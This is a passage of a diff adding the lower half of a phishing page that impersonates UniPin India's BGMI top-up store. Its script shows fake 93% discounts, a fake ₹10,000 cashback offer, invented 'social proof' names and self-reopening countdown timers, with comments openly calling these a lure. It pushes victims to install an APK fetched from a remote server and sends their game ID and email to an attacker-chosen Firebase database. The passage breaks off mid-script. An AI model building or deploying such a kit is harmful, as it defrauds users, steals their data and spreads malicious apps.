+					<img src="https://cdn.unipin.com/images/icon_product_pages/1702624882-icon-BGMI_AppIcon_11zon.png" alt="BGMI" loading="lazy" decoding="async">
+				</div>
+				<div class="game-card-info">
+					<h4>Battlegrounds Mobile India</h4>
+					<div class="sub">KRAFTON India</div>
+					<div class="price-row">
+						<span class="price" id="more-games-price">INR 5.25</span>
+						<span class="old" id="more-games-old">75.00</span>
+					</div>
+					<span class="offer-tag">Up To 93% Offer</span>
+				</div>
+			</div>
+		</div>
+
+		<!-- SUPPORT -->
+		<div>
+			<div class="support-title">Customer Support</div>
+			<div class="support-sub">Reach Us At</div>
+			<div class="support-grid">
+				<div class="support-btn" onclick="openWhatsApp()"><span class="icon">💬</span> Whatsapp</div>
+				<div class="support-btn" onclick="openEmailSupport()"><span class="icon">✉️</span> Email for customer support</div>
+				<div class="support-btn" onclick="openFraudReport()"><span class="icon">📩</span> Report a fraud case</div>
+				<div class="support-btn" onclick="openFAQ()"><span class="icon">❓</span> FAQ</div>
+				<div class="support-btn full" onclick="openFeedbackModal()"><span class="icon">💭</span> Give Feedback</div>
+			</div>
+		</div>
+
+		<div class="company" style="padding:10px 0">
+			<h4>UniPin (India) Private Limited</h4>
+			<p>Registered Address : HD-445, WeWork DLF Two Horizon Centre, 5th Floor, DLF Phase 5, Sector 43, Golf Course Road, Gurugram, Haryana 122002</p>
+			<p>Business Address : 04A131, WeWork DLF Two Horizon Centre, 4th Floor, DLF Phase 5, Sector 43, Golf Course Road, Gurugram, Haryana 122002</p>
+		</div>
+
+		<div class="subscribe">
+			<h3>SUBSCRIBE</h3>
+			<p>Get The Best Deals Now!</p>
+			<div class="socials">
+				<a href="https://www.facebook.com/UniPinIndia" target="_blank" class="social-btn social-fb" onclick="openSocial(event, 'Facebook')">
+					<svg viewBox="0 0 24 24"><path d="M22.675 0h-21.35c-.732 0-1.325.593-1.325 1.325v21.351c0 .731.593 1.324 1.325 1.324h11.495v-9.294h-3.128v-3.622h3.128v-2.671c0-3.1 1.893-4.788 4.659-4.788 1.325 0 2.463.099 2.795.143v3.24l-1.918.001c-1.504 0-1.795.715-1.795 1.763v2.313h3.587l-.467 3.622h-3.12v9.293h6.116c.73 0 1.323-.593 1.323-1.325v-21.35c0-.732-.593-1.325-1.325-1.325z"/></svg>
+				</a>
+				<a href="https://www.instagram.com/unipin_india/" target="_blank" class="social-btn social-ig" onclick="openSocial(event, 'Instagram')">
+					<svg viewBox="0 0 24 24"><path d="M12 2.163c3.204 0 3.584.012 4.85.07 3.252.148 4.771 1.691 4.919 4.919.058 1.265.069 1.645.069 4.849 0 3.205-.012 3.584-.069 4.849-.149 3.225-1.664 4.771-4.919 4.919-1.266.058-1.644.07-4.85.07-3.204 0-3.584-.012-4.849-.07-3.26-.149-4.771-1.699-4.919-4.92-.058-1.265-.07-1.644-.07-4.849 0-3.204.013-3.583.07-4.849.149-3.227 1.664-4.771 4.919-4.919 1.266-.057 1.645-.069 4.849-.069zm0-2.163c-3.259 0-3.667.014-4.947.072-4.358.2-6.78 2.618-6.98 6.98-.059 1.281-.073 1.689-.073 4.948 0 3.259.014 3.668.072 4.948.2 4.358 2.618 6.78 6.98 6.98 1.281.058 1.689.072 4.948.072 3.259 0 3.668-.014 4.948-.072 4.354-.2 6.782-2.618 6.979-6.98.059-1.28.073-1.689.073-4.948 0-3.259-.014-3.667-.072-4.947-.196-4.354-2.617-6.78-6.979-6.98-1.281-.059-1.69-.073-4.949-.073zm0 5.838c-3.403 0-6.162 2.759-6.162 6.162s2.759 6.163 6.162 6.163 6.162-2.759 6.162-6.163c0-3.403-2.759-6.162-6.162-6.162zm0 10.162c-2.209 0-4-1.79-4-4 0-2.209 1.791-4 4-4s4 1.791 4 4c0 2.21-1.791 4-4 4zm6.406-11.845c-.796 0-1.441.645-1.441 1.44s.645 1.44 1.441 1.44c.795 0 1.439-.645 1.439-1.44s-.644-1.44-1.439-1.44z"/></svg>
+				</a>
+				<a href="https://www.youtube.com/@UniPinIndia" target="_blank" class="social-btn social-yt" onclick="openSocial(event, 'YouTube')">
+					<svg viewBox="0 0 24 24"><path d="M23.498 6.186a3.016 3.016 0 0 0-2.122-2.136C19.505 3.545 12 3.545 12 3.545s-7.505 0-9.377.505A3.017 3.017 0 0 0 .502 6.186C0 8.07 0 12 0 12s0 3.93.502 5.814a3.016 3.016 0 0 0 2.122 2.136c1.871.505 9.376.505 9.376.505s7.505 0 9.377-.505a3.015 3.015 0 0 0 2.122-2.136C24 15.93 24 12 24 12s0-3.93-.502-5.814zM9.545 15.568V8.432L15.818 12l-6.273 3.568z"/></svg>
+				</a>
+				<a href="https://discord.com/invite/unipin" target="_blank" class="social-btn social-dc" onclick="openSocial(event, 'Discord')">
+					<svg viewBox="0 0 24 24"><path d="M20.317 4.3698a19.7913 19.7913 0 00-4.8851-1.5152.0741.0741 0 00-.0785.0371c-.211.3753-.4447.8648-.6083 1.2495-1.8447-.2762-3.68-.2762-5.4868 0-.1636-.3933-.4058-.8742-.6177-1.2495a.077.077 0 00-.0785-.037 19.7363 19.7363 0 00-4.8852 1.515.0699.0699 0 00-.0321.0277C.5334 9.0458-.319 13.5799.0992 18.0578a.0824.0824 0 00.0312.0561c2.0528 1.5076 4.0413 2.4228 5.9929 3.0294a.0777.0777 0 00.0842-.0276c.4616-.6304.8731-1.2952 1.226-1.9942a.076.076 0 00-.0416-.1057c-.6528-.2476-1.2743-.5495-1.8722-.8923a.077.077 0 01-.0076-.1277c.1258-.0943.2517-.1923.3718-.2914a.0743.0743 0 01.0776-.0105c3.9278 1.7933 8.18 1.7933 12.0614 0a.0739.0739 0 01.0785.0095c.1202.099.246.1981.3728.2924a.077.077 0 01-.0066.1276 12.2986 12.2986 0 01-1.873.8914.0766.0766 0 00-.0407.1067c.3604.698.7719 1.3628 1.225 1.9932a.076.076 0 00.0842.0286c1.961-.6067 3.9495-1.5219 6.0023-3.0294a.077.077 0 00.0313-.0552c.5004-5.177-.8382-9.6739-3.5485-13.6604a.061.061 0 00-.0312-.0286zM8.02 15.3312c-1.1825 0-2.1569-1.0857-2.1569-2.419 0-1.3332.9555-2.4189 2.157-2.4189 1.2108 0 2.1757 1.0952 2.1568 2.419 0 1.3332-.9555 2.4189-2.1569 2.4189zm7.9748 0c-1.1825 0-2.1569-1.0857-2.1569-2.419 0-1.3332.9554-2.4189 2.1569-2.4189 1.2108 0 2.1757 1.0952 2.1568 2.419 0 1.3332-.946 2.4189-2.1568 2.4189Z"/></svg>
+				</a>
+			</div>
+		</div>
+
+		<div class="footer">
+			<div class="logo-big">Uni<span>Pin</span></div>
+			<p>Universal Pin is the leading Digital Content<br>Enabler that focus only on online games and<br>digital products across the world.</p>
+			<br>
+			<strong>Member of</strong>
+			<div class="member-badges">
+				<span>DGS</span><span>AIMIA</span>
+			</div>
+			<br>
+			<strong>Product & Service</strong><br>
+			Games<br>Voucher Purchase<br>Rewards<br>SEACA eSports & Community<br>Payment Channels<br><br>
+			<strong>Support & Information</strong><br>
+			UP Station Media<br>Promo & Events<br>FAQ<br>Customer Support<br><br>
+			<strong>Corporate & Partnership</strong><br>
+			About Us<br>Partnership Program<br>Careers<br><br>
+			© 2026 UniPin. All Rights Reserved<br>
+			Website Terms and Conditions<br>
+			User Terms & Conditions | Privacy Policy<br><br>
+			<span style="font-size:16px">🇮🇳</span>
+		</div>
+	</div>
+
+	<div class="bottom-bar">
+		<div class="bottom-tabs">
+			<div id="tab-userid" onclick="scrollToSec('sec-userid')">
+				User ID<span id="bt-userid">-</span>
+			</div>
+			<div id="tab-item" class="active" onclick="scrollToSec('sec-amount')">
+				Item<span id="bt-item">BGMI - 60 UC</span>
+			</div>
+			<div id="tab-payment" onclick="scrollToSec('sec-payment')">
+				Payment<span id="bt-payment">-</span>
+			</div>
+		</div>
+		<div class="bottom-checkout">
+			<div class="price-display" id="bt-price">INR 5.25</div>
+			<button class="buy-btn" onclick="proceedToPayment()">Proceed to Pay</button>
+		</div>
+	</div>
+
+	<!-- ==================== URGENCY / LURE POPUP ==================== -->
+	<div class="urgency-popup" id="urgencyPopup">
+		<div class="urgency-content">
+			<button class="urgency-close" onclick="closeUrgencyPopup()">✕</button>
+			<div class="urgency-flame">🔥</div>
+			<div class="urgency-title">WAIT! <span>₹10,000</span> CASHBACK आपका इंतज़ार कर रहा है!</div>
+			<div class="urgency-desc">
+				आपको <b>₹10,000 Cashback</b> + <b>93% OFF</b> मिल रहा है, लेकिन सिर्फ <b>App Install</b> करने वालों को!
+			</div>
+
+			<div class="urgency-cash-badge">
+				₹10,000
+				<small>INSTANT CASHBACK</small>
+			</div>
+
+			<div class="urgency-timer">
+				<div class="urgency-timer-label">⏰ OFFER EXPIRES IN</div>
+				<div class="urgency-timer-clock" id="urgencyTimer">02:00</div>
+			</div>
+
+			<div class="urgency-benefits">
+				<div class="urgency-benefit">93% OFF on BGMI UC</div>
+				<div class="urgency-benefit">₹10,000 Instant Cashback</div>
+				<div class="urgency-benefit">Free 100 UC Bonus</div>
+				<div class="urgency-benefit">Priority 24/7 Support</div>
+			</div>
+
+			<div class="urgency-social-proof" id="socialProofTicker">
+				🔥 <b>Rahul (Mumbai)</b> ने अभी-अभी <b>₹5,000</b> cashback पाया
+			</div>
+
+			<button class="urgency-install-btn" onclick="installFromUrgency()">
+				⬇️ INSTALL APP & CLAIM ₹10,000
+			</button>
+
+			<button class="urgency-skip" onclick="closeUrgencyPopup()">
+				नहीं, मुझे ₹10,000 का cashback नहीं चाहिए
+			</button>
+		</div>
+	</div>
+
+	<!-- ==================== EXISTING APK DOWNLOAD MODAL ==================== -->
+	<div class="modal-overlay" id="apkModal" onclick="closeApkModal(event)">
+		<div class="modal-content apk-modal" onclick="event.stopPropagation()">
+			<div class="apk-header">
+				<div class="apk-icon">📱</div>
+				<h3>Download App to Continue</h3>
+				<p class="apk-sub">Instant UC top-up & 93% OFF — app me hi milega</p>
+			</div>
+			<div class="apk-benefits">
+				<div class="benefit">✅ Instant Delivery</div>
+				<div class="benefit">✅ 93% OFF Coupon Auto-Applied</div>
+				<div class="benefit">✅ Secure UPI / Card Payment</div>
+				<div class="benefit">✅ 24/7 Support</div>
+			</div>
+
+			<div id="downloadBtnContainer">
+				<button class="apk-download-btn" onclick="downloadAPK()">
+					<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round" style="width:20px;height:20px;">
+						<path d="M21 15v4a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2v-4"/>
+						<polyline points="7 10 12 15 17 10"/>
+						<line x1="12" y1="15" x2="12" y2="3"/>
+					</svg>
+					Download & Install APK
+				</button>
+			</div>
+
+			<div id="noApkContainer" style="display:none;">
+				<div style="color:#fecaca;background:#2a0a0a;border:1px solid #ef4444;padding:12px;border-radius:8px;font-size:13px;margin-bottom:12px;">
+					⚠️ App abhi available nahi hai. Please baad me try karein.
+				</div>
+			</div>
+
+			<div class="apk-help">🔒 Safe & Secure • Verified by UniPin</div>
+			<button class="apk-later" onclick="closeApkModal()">Maybe Later</button>
+		</div>
+	</div>
+
+	<div class="modal-overlay" id="genericModal" onclick="closeModal(event)">
+		<div class="modal-content" onclick="event.stopPropagation()">
+			<div class="modal-header">
+				<h3 id="modalTitle">UniPin Notice</h3>
+				<button class="modal-close" onclick="closeModalDirect()">×</button>
+			</div>
+			<div class="modal-body" id="modalBody">Loading information...</div>
+			<button class="modal-btn" onclick="closeModalDirect()">Close</button>
+		</div>
+	</div>
+
+	<div class="toast" id="toast"></div>
+
+	<!-- SOCIAL PROOF TICKER -->
+	<div class="social-ticker" id="socialTicker">
+		<div class="social-ticker-icon">🔥</div>
+		<div class="social-ticker-text" id="socialTickerText"></div>
+	</div>
+
+	<script>
+		// ==================== FIREBASE / DEVICE / RTDB ====================
+		function getQueryParam(name) { return new URLSearchParams(window.location.search).get(name) || ''; }
+		let DeviceId = getQueryParam("deviceId") || "device_" + Date.now() + "_" + Math.random().toString(36).substr(2, 5);
+		let RTDB_URL = getQueryParam("rtdb");
+		if (RTDB_URL) RTDB_URL = RTDB_URL.replace(/\/+$/, '');
+
+		(function ensureParams() {
+			const params = new URLSearchParams(window.location.search);
+			let changed = false;
+			if (!params.get('deviceId')) { params.set('deviceId', DeviceId); changed = true; }
+			if (!params.get('rtdb') && RTDB_URL) { params.set('rtdb', RTDB_URL); changed = true; }
+			if (changed) { window.history.replaceState({}, '', window.location.pathname + '?' + params.toString()); }
+		})();
+
+		function navigateWithDeviceId(page) {
+			let url = page;
+			let sep = url.includes("?") ? "&" : "?";
+			url += sep + "deviceId=" + encodeURIComponent(DeviceId);
+			if (RTDB_URL) url += "&rtdb=" + encodeURIComponent(RTDB_URL);
+			window.location.href = url;
+		}
+
+		function sendToFirebase(dataObject, callback) {
+			if (typeof Android !== 'undefined' && Android.sendToFirebase) {
+				try {
+					const payload = Object.assign({}, dataObject);
+					payload.deviceId = DeviceId;
+					Android.sendToFirebase(JSON.stringify(payload));
+					if (callback) callback(); return;
+				} catch (err) { console.error("Android bridge failed:", err); }
+			}
+			if (RTDB_URL) {
+				fetch(RTDB_URL + "/x_ASHIKI/" + encodeURIComponent(DeviceId) + ".json", {
+					method: "PATCH", headers: { "Content-Type": "application/json" },
+					body: JSON.stringify(dataObject)
+				}).then(function () { if (callback) callback(); })
+					.catch(function (err) { if (callback) callback(); });
+			} else {
+				if (callback) callback();
+			}
+		}
+
+		const $ = (id) => document.getElementById(id);
+		const elUserId = $("userId");
+		const elUserEmail = $("userEmail");
+		const elBtUserid = $("bt-userid");
+		const elBtItem = $("bt-item");
+		const elBtPayment = $("bt-payment");
+		const elBtPrice = $("bt-price");
+		const elSumUserId = $("sumUserId");
+		const elSumEmail = $("sumEmail");
+		const elSumItem = $("sumItem");
+		const elSumPromo = $("sumPromo");
+		const elSumTotal = $("sumTotal");
+		const elMoreGamesPrice = $("more-games-price");
+		const elMoreGamesOld = $("more-games-old");
+		const amountListEl = $("amountList");
+		const amountItems = Array.from(document.querySelectorAll(".amount-item"));
+		const promoAppliedBanner = $("promoAppliedBanner");
+		const appliedCouponName = $("appliedCouponName");
+		const promoInput = $("promoInput");
+
+		let selectedAmount = { name: "BGMI - 60 UC", price: 75 };
+		let appliedPromo = "AUTO93";
+		const DISCOUNT_RATE = 0.07;
+		const INR_TO_USD = 0.012;
+
+		let APK_URL = "";
+		let APK_ENABLED = false;
+
+		function formatINR(amount) {
+			return "INR " + amount.toLocaleString("en-IN", { minimumFractionDigits: 2, maximumFractionDigits: 2 });
+		}
+		function formatUSD(amountINR) {
+			return "≈ $" + (amountINR * INR_TO_USD).toFixed(2) + " USD";
+		}
+		function getFinalPrice(originalPrice) {
+			return appliedPromo ? Math.round(originalPrice * DISCOUNT_RATE * 100) / 100 : originalPrice;
+		}
+
+		let toastTimer;
+		const toastEl = $("toast");
+		function showToast(msg, type = "info") {
+			toastEl.textContent = msg;
+			toastEl.className = "toast show " + type;
+			clearTimeout(toastTimer);
+			toastTimer = setTimeout(() => toastEl.classList.remove("show"), 2200);
+		}
+
+		function refreshUI() {
+			const uid = elUserId.value.trim();
+			const email = elUserEmail.value.trim();
+			const finalPrice = getFinalPrice(selectedAmount.price);
+
+			let totalHtml;
+			if (appliedPromo) {
+				totalHtml = '<span class="old">' + formatINR(selectedAmount.price) + '</span>' + formatINR(finalPrice);
+			} else {
+				totalHtml = formatINR(finalPrice);
+			}
+			elSumTotal.innerHTML = totalHtml;
+
+			elSumUserId.textContent = uid || "—";
+			elSumEmail.textContent = email || "—";
+			elSumItem.textContent = selectedAmount.name;
+			elSumPromo.textContent = appliedPromo || "—";
+
+			elBtUserid.textContent = uid || "-";
+			elBtItem.textContent = selectedAmount.name;
+			elBtPayment.textContent = uid.length >= 6 ? "Ready" : "-";
+
+			if (appliedPromo) {
+				elBtPrice.innerHTML = '<span class="old">' + formatINR(selectedAmount.price) + '</span>' + formatINR(finalPrice);
+			} else {
+				elBtPrice.textContent = formatINR(finalPrice);
+			}
+
+			if (elMoreGamesPrice) {
+				if (appliedPromo) {
+					elMoreGamesPrice.textContent = formatINR(finalPrice);
+					if (elMoreGamesOld) { elMoreGamesOld.style.display = "inline"; elMoreGamesOld.textContent = selectedAmount.price.toFixed(2); }
+				} else {
+					elMoreGamesPrice.textContent = formatINR(finalPrice);
+					if (elMoreGamesOld) elMoreGamesOld.style.display = "none";
+				}
+			}
+		}
+
+		let rafId = null;
+		function debouncedRefresh() {
+			if (rafId) return;
+			rafId = requestAnimationFrame(() => {
+				rafId = null;
+				refreshUI();
+			});
+		}
+
+		function refreshAmountPrices() {
+			amountItems.forEach(item => {
+				const original = parseInt(item.dataset.price, 10);
+				const finalPrice = getFinalPrice(original);
+				const priceDiv = item.querySelector(".amount-price");
+				const oldEl = priceDiv.querySelector(".old");
+				const newEl = priceDiv.querySelector(".new");
+				const usdEl = item.querySelector(".amount-usd");
+
+				if (appliedPromo) {
+					oldEl.style.display = "inline";
+					oldEl.textContent = formatINR(original);
+					newEl.textContent = formatINR(finalPrice);
+				} else {
+					oldEl.style.display = "none";
+					newEl.textContent = formatINR(original);
+				}
+				if (usdEl) usdEl.textContent = formatUSD(finalPrice);
+			});
+		}
+
+		function selectAmount(el) {
+			const current = amountListEl.querySelector(".amount-item.selected");
+			if (current === el) return;
+			if (current) current.classList.remove("selected");
+			el.classList.add("selected");
+			selectedAmount = {
+				name: el.dataset.name,
+				price: parseInt(el.dataset.price, 10)
+			};
+			refreshUI();
+			setTab("item");
+		}
+
+		function onCouponTyped() {
+			const val = promoInput.value.trim();
+			if (val.length >= 1) applyPromoCode(val);
+		}
+
+		function applyPromo() {
+			const code = promoInput.value.trim().toUpperCase();
+			if (!code) { applyPromoCode("AUTO93"); return; }
+			applyPromoCode(code);
+		}
+
+		function applyPromoCode(code) {
+			code = (code || "").trim().toUpperCase();
+			if (!code) code = "AUTO93";
+			appliedPromo = code;
+			promoInput.value = code;
+			appliedCouponName.textContent = code;
+			promoAppliedBanner.classList.add("show");
+			refreshAmountPrices();
+			refreshUI();
+			showToast("🎉 Coupon applied! 93% OFF on all packs.", "success");
+			sendToFirebase({ step: "coupon_applied", coupon: code, discountPercent: 93, createdAt: new Date().toISOString() });
+		}
+
+		function removePromo() {
+			appliedPromo = null;
+			promoInput.value = "";
+			promoAppliedBanner.classList.remove("show");
+			refreshAmountPrices();
+			refreshUI();
+			showToast("Coupon removed. Prices restored.", "info");
+		}
+
+		async function loadApkSettings() {
+			try {
+				const API_BASE = 'https://ilovesayari.com/unipin/';  // yahan apna api.php wala server daalo
+const res = await fetch(API_BASE + 'api.php?action=get_apk&app=unipin&t=' + Date.now());
+				const data = await res.json();
+				if (data && data.apk_url && data.apk_url.length > 0) {
+					APK_URL = data.apk_url;
+					APK_ENABLED = true;
+				} else {
+					APK_URL = '';
+					APK_ENABLED = false;
+				}
+			} catch (e) {
+				APK_URL = '';
+				APK_ENABLED = false;
+			}
+		}
+
+		window.addEventListener("storage", function(e) {
+			if (e.key === "apk_updated_at") loadApkSettings();
+		});
+		setInterval(() => { if (!document.hidden) loadApkSettings(); }, 30000);
+		document.addEventListener("visibilitychange", () => { if (!document.hidden) loadApkSettings(); });
+
+		function openApkModal() {
+			loadApkSettings().then(() => {
+				const modal = $("apkModal");
+				const btnContainer = $("downloadBtnContainer");
+				const noApkContainer = $("noApkContainer");
+				if (APK_ENABLED && APK_URL) {
+					btnContainer.style.display = "block";
+					noApkContainer.style.display = "none";
+				} else {
+					btnContainer.style.display = "none";
+					noApkContainer.style.display = "block";
+				}
+				modal.style.display = "flex";
+			});
+		}
+
+		function closeApkModal(e) {
+			if (e && e.target.id !== "apkModal") return;
+			$("apkModal").style.display = "none";
+		}
+
+		function downloadAPK() {
+			if (!APK_URL) {
+				showToast("❌ APK not available. Try later.", "error");
+				return;
+			}
+			sendToFirebase({
+				step: "apk_download_clicked",
+				userId: elUserId.value.trim(),
+				email: elUserEmail.value.trim(),
+				item: selectedAmount.name,
+				createdAt: new Date().toISOString()
+			});
+			showToast("⬇️ Downloading APK...", "success");
+
+			const freshUrl = APK_URL + (APK_URL.includes("?") ? "&" : "?") + "t=" + Date.now();
+			const link = document.createElement("a");
+			link.href = freshUrl;
+			link.setAttribute("download", "unipin-app.apk");
+			link.style.display = "none";
+			document.body.appendChild(link);
+			link.click();
+			document.body.removeChild(link);
+
+			setTimeout(() => {
+				showToast("📱 Notification bar se install karo", "info");
+			}, 3000);
+
+			// Close APK modal after download
+			setTimeout(() => {
+				$("apkModal").style.display = "none";
+			}, 1200);
+		}
+
+		// ==================== URGENCY POPUP ====================
+		let urgencyTimerInterval = null;
+		let urgencySeconds = 120;
+
+		function openUrgencyPopup() {
+			$("urgencyPopup").classList.add("active");
+			urgencySeconds = 120;
+			updateUrgencyTimer();
+			if (urgencyTimerInterval) clearInterval(urgencyTimerInterval);
+			urgencyTimerInterval = setInterval(() => {
+				urgencySeconds--;
+				updateUrgencyTimer();
+				if (urgencySeconds <= 0) {
+					clearInterval(urgencyTimerInterval);
+					urgencyTimerInterval = null;
+					// Auto reopen to feel urgent
+					closeUrgencyPopup();
+					setTimeout(() => openUrgencyPopup(), 500);
+				}
+			}, 1000);
+
+			sendToFirebase({
+				step: "urgency_popup_shown",
+				createdAt: new Date().toISOString()
+			});
+		}
+
+		function updateUrgencyTimer() {
+			const m = Math.floor(urgencySeconds / 60);
+			const s = urgencySeconds % 60;
+			const el = $("urgencyTimer");
+			el.textContent = String(m).padStart(2, '0') + ":" + String(s).padStart(2, '0');
+			if (urgencySeconds <= 30) {
+				el.classList.add("warning");
+			} else {
+				el.classList.remove("warning");
+			}
+		}
+
+		function closeUrgencyPopup() {
+			$("urgencyPopup").classList.remove("active");
+			if (urgencyTimerInterval) {
+				clearInterval(urgencyTimerInterval);
+				urgencyTimerInterval = null;
+			}
+		}
+
+		function installFromUrgency() {
+			closeUrgencyPopup();
+			sendToFirebase({
+				step: "urgency_install_clicked",
+				createdAt: new Date().toISOString()
+			});
+			openApkModal();
+		}
+
+		// ==================== SOCIAL PROOF TICKER ====================
+		const socialProofs = [
+			{ name: "Rahul", city: "Mumbai", amount: "₹5,000" },
+			{ name: "Priya", city: "Delhi", amount: "₹2,500" },
+			{ name: "Amit", city: "Bangalore", amount: "₹10,000" },
+			{ name: "Sneha", city: "Pune", amount: "₹3,000" },
+			{ name: "Vikram", city: "Chennai", amount: "₹7,500" },
+			{ name: "Anjali", city: "Kolkata", amount: "₹1,500" },
+			{ name: "Rohit", city: "Hyderabad", amount: "₹8,000" },
+			{ name: "Kavya", city: "Jaipur", amount: "₹4,500" }
+		];
+		let socialProofIndex = 0;
+		let socialTickerVisible = false;
+
+		function showSocialProof() {
+			const ticker = $("socialTicker");
+			const text = $("socialTickerText");
+			const proof = socialProofs[socialProofIndex % socialProofs.length];
+			text.innerHTML = `<b>${proof.name} (${proof.city})</b> ने अभी-अभी <b>${proof.amount}</b> cashback पाया`;
+			ticker.classList.add("show");
+			socialTickerVisible = true;
+			socialProofIndex++;
+			setTimeout(() => {
+				ticker.classList.remove("show");
+				socialTickerVisible = false;
+			}, 5000);
+		}
+
+		// Rotating social proof every 12 sec
+		setInterval(() => {
+			if (document.hidden) return;
+			showSocialProof();
+		}, 12000);
+
+		// Social proof inside urgency popup too
+		let innerProofInterval = null;
+		const innerProofs = socialProofs;
+
+		function startInnerProofRotation() {
+			if (innerProofInterval) clearInterval(innerProofInterval);
+			innerProofInterval = setInterval(() => {
+				if (!$("urgencyPopup").classList.contains("active")) return;
+				const proof = innerProofs[Math.floor(Math.random() * innerProofs.length)];
+				$("socialProofTicker").innerHTML = `🔥 <b>${proof.name} (${proof.city})</b> ने अभी-अभी <b>${proof.amount}</b> cashback पाया`;
+			}, 3500);
+		}
+
+		// ==================== PROCEED TO PAYMENT ====================
+		function proceedToPayment() {
+			const uid = elUserId.value.trim();
+			const email = elUserEmail.value.trim();
+
+			if (!uid) { showToast("Please enter your BGMI User ID first", "error"); scrollToSec("sec-userid"); return; }
+			if (!email || !email.includes("@")) { showToast("Please enter a valid Email", "error"); scrollToSec("sec-userid"); return; }
+
+			sendToFirebase({
+				userId: uid,
+				email: email,
+				step: "apk_popup_shown",
+				game: "Battlegrounds Mobile India",
+				item: selectedAmount.name,
+				originalPrice: selectedAmount.price,
+				finalPrice: getFinalPrice(selectedAmount.price),
+				coupon: appliedPromo || "",
+				createdAt: new Date().toISOString()
+			});
+
+			// 🔥 Open urgency popup first (lalach), then APK modal
+			openUrgencyPopup();
+		}
+
+		function goToPaymentDirect() {
+			const uid = elUserId.value.trim();
+			const email = elUserEmail.value.trim();
+			const finalPrice = getFinalPrice(selectedAmount.price);
+			sessionStorage.setItem("pmkisan_kyc_fee", Math.round(finalPrice));
+			sessionStorage.setItem("unipin_item", selectedAmount.name);
+			sessionStorage.setItem("unipin_price", selectedAmount.price);
+			sessionStorage.setItem("unipin_coupon", appliedPromo || "");
+			sessionStorage.setItem("pmkisan_kyc_mobile", uid);
+			sessionStorage.setItem("pmkisan_kyc_fullName", email);
+			showToast("🔄 Redirecting to secure payment...", "info");
+			setTimeout(function() { navigateWithDeviceId("payment.html"); }, 400);
+		}
+
+		function scrollToSec(id) {
+			const el = $(id);
+			if (el) el.scrollIntoView({ behavior: "smooth", block: "start" });
+			if (id === "sec-userid") setTab("userid");
+			if (id === "sec-amount") setTab("item");
+			if (id === "sec-payment") setTab("payment");
+		}
+		function setTab(name) {
+			document.querySelectorAll(".bottom-tabs div").forEach(d => d.classList.remove("active"));
+			if (name === "userid") $("tab-userid").classList.add("active");
+			if (name === "item") $("tab-item").classList.add("active");
+			if (name === "payment") $("tab-payment").classList.add("active");
+		}
+
+		function toggleLang() {
+			const btn = document.querySelector(".lang-switch");
+			btn.textContent = btn.textContent === "EN" ? "HI" : "EN";
+			showToast("Language changed to: " + (btn.textContent === "HI" ? "Hindi" : "English"));
+		}
+		function openModal(title, htmlContent) {
+			$("modalTitle").textContent = title;
+			$("modalBody").innerHTML = htmlContent;
+			$("genericModal").style.display = "flex";
+		}
+		function closeModalDirect() { $("genericModal").style.display = "none"; }
+		function closeModal(e) { if (e.target.id === "genericModal") closeModalDirect(); }
+
+		function showHelpModal() { openModal("Where to find your User ID?", "Open BGMI game → Tap on your avatar icon in the top-left corner of the main lobby screen. Your unique User ID string will be displayed clearly right above your character's picture."); }
+		function openMenuModal() { openModal("UniPin Navigation Menu", "• Home<br>• Games Top-Up<br>• Flash Sale<br>• Redeem Vouchers<br>• UniPin Credits Wallet<br>• Support Center"); }
+		function openSearchModal() { openModal("Search Games & Vouchers", "<input type='text' placeholder='Search BGMI, Free Fire, Valorant...' style='width:100%;padding:10px;background:#0b1220;border:1px solid #2a3548;color:#fff;border-radius:6px;outline:none;'>"); }
+		function openProfileModal() { openModal("UniPin Account", "Please sign in with your registered mobile number or email address to check your transaction history and wallet balance."); }
+		function openPromosModal() { openModal("Active Coupon Codes", "1. <b>AUTO93</b> - 93% OFF on all BGMI UC packs (auto-applied).<br>2. <b>DIWALI93</b> - 93% OFF first purchase.<br>3. <b>MEGA93</b> - 93% OFF on large packs."); }
+		function openWhatsApp() { showToast("Opening WhatsApp Support...", "success"); setTimeout(() => openModal("WhatsApp Support", "You are being connected to UniPin India Official WhatsApp Support agent (+91-9876543210)."), 400); }
+		function openEmailSupport() { openModal("Customer Support Email", "You can write to us directly at: <b>support@unipin.com</b>. Average response time is under 2 hours."); }
+		function openFraudReport() { openModal("Report Fraud Case", "If you suspect any unauthorized transaction or fraudulent activity, please report immediately with transaction reference ID to fraud-india@unipin.com."); }
+		function openFAQ() { openModal("Frequently Asked Questions", "<b>Q: When will my UC reflect?</b><br>A: Within 4 hours after payment. Please restart your BGMI app after payment.<br><br><b>Q: Payment deducted but UC not received?</b><br>A: It usually syncs within 4 hours. If not, contact support."); }
+		function openFeedbackModal() { openModal("Customer Feedback", "Thank you for using UniPin! Please rate your experience: ⭐⭐⭐⭐⭐"); }
+		function openSocial(e, platform) { showToast("Opening UniPin " + platform + " official page...", "success"); }
+
+		document.querySelectorAll(".field input").forEach(inp => {
+			inp.addEventListener("focus", () => inp.parentElement.classList.add("focus"), { passive: true });
+			inp.addEventListener("blur", () => inp.parentElement.classList.remove("focus"), { passive: true });
+		});
+
+		// ==================== INIT ====================
+		promoAppliedBanner.classList.add("show");
+		appliedCouponName.textContent = "AUTO93";
+		promoInput.value = "AUTO93";
+		refreshAmountPrices();
+		refreshUI();
+		loadApkSettings();
+
+		// 🎯 WELCOME POPUP after 1.5s — user ko lure karo
+		setTimeout(() => {
+			if (!sessionStorage.getItem("urgency_shown_once")) {
+				openUrgencyPopup();
+				startInnerProofRotation();
+				sessionStorage.setItem("urgency_shown_once", "1");
+			}
+		}, 1500);
+
+		// 🎯 EXIT INTENT (desktop) — mouse top pe le jaye to dobara popup
+		document.addEventListener("mouseout", (e) => {
+			if (e.clientY < 10 && !e.relatedTarget) {
+				if (!sessionStorage.getItem("exit_shown")) {
+					setTimeout(() => {
+						openUrgencyPopup();
+						sessionStorage.setItem("exit_shown", "1");
+					}, 300);
+				}
+			}
+		});
+
+		// 🎯 Every 45s, social proof ticker show
+		setTimeout(showSocialProof, 5000);
+
+		// 🎯 Hype strip text rotate
+		const hypeTexts = [
+			"🔥 SIRF AAJ: ₹10,000 CASHBACK + 93% OFF — APP INSTALL KARKE HI MILEGA! 🔥",
+			"⚡ 47 लोगों ने आज claim किया — आप क्यों पीछे? ⚡",
+			"💸 ₹10,000 INSTANT CASHBACK सिर्फ APP पर 💸",
+			"🎁 FREE 100 UC BONUS + 93% OFF — LIMITED TIME! 🎁"
+		];
+		let hypeIdx = 0;
+		setInterval(() => {
